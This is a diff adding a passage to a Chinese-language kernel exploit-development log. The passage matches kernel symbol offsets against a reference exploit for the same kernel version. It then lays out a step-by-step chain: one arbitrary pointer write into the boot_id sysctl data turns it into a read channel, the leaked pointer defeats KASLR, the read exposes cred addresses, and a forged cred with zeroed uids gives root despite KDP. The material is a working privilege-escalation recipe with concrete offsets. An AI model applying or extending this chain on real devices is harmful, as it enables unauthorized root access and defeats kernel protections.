@@ -3461,3 +3461,39 @@ G12_R1_RIGHT_CRED=1      → g_right = g_cred_addr（假 cred 载体地址；载
    这与参考仓库的 boot_id→loggers 做法一致（他们的值 &loggers[0][0] 就是 .bss 可写地址）
 下一步：查我们内核里 loggers[] / nfulnl_logger 的偏移（syms 里有的话），按同法实现读通道
 ```
+
+## A241 ★★★ 我们的 .data 布局与参考仓库(z3q, 同内核版本)**逐符号吻合**
+
+### 原始输出（syms.txt）
+```
+ffffff800ac25dc8 t loggers
+ffffff800ac25ea0 t nfulnl_logger
+ffffff800accd890 T random_table
+```
+### 与参考 target.h 的对照（全部减 KIMAGE_TEXT_BASE=0xffffff8008080000）
+```
+ours loggers       off 0x2ba5dc8   ==  参考 SLIDE_LOGGERS_0_1_OFF  0x02ba5dc8   ✓✓
+ours nfulnl_logger off 0x2ba5ea0   ==  参考 SLIDE_NFULNL_LOGGER_OFF 0x02ba5ea0   ✓✓
+ours random_table  off 0x2c4d890   ⇒ 参考 boot_id entry 的 .data 槽 0x2c4d998 = random_table+0x108 ✓
+⇒ 同一 .config/同一布局 ⇒ 参考的"读通道"配方可直接用于本机
+   （也侧面印证 TASK_PI_BLOCKED_ON 0x8f8 等偏移可靠）
+```
+
+### 读通道配方（我们写原语的约束正好满足）
+```
+① 一次指针写：*(random_table+0x108) = &loggers[0][0] = 0xffffff800ac25dc8
+   （值是 .data 地址 ⇒ 形状(a) 的附带写落在 .data 可写区；参考已证明可行）
+② 读 /proc/sys/kernel/random/boot_id ⇒ 内核从 loggers 处取 16B 当 UUID 打印
+   ⇒ 泄漏 loggers[0] = &nfulnl_logger（内核 .text 指针）⇒ KASLR slide
+③ 更进一步：把 .data 指向**任意可读地址**就能读 16B——但我们的写值必须"可写地址"
+   ⇒ 先自举出一次"可写值"写入，再用其它手段扩大（如 loggers 链、nf_logger 数组）
+```
+
+### 判据 B 的路线（重排后）
+```
+Step1 CLEAN1 干净写（等设备）→ 证明写可重复
+Step2 用一次写装 boot_id 读通道 → 验证"读"成立
+Step3 用读拿到 init_user_ns / 当前 cred 的真实地址（可读即证明 KDP 只挡写不挡读）
+Step4 假 cred（复制真实 cred 的 user/group_info/security 指针，只把 uid/euid/fsuid 改 0）
+       + 指针写 *(task->cred)=fake ⇒ getuid()==0
+```
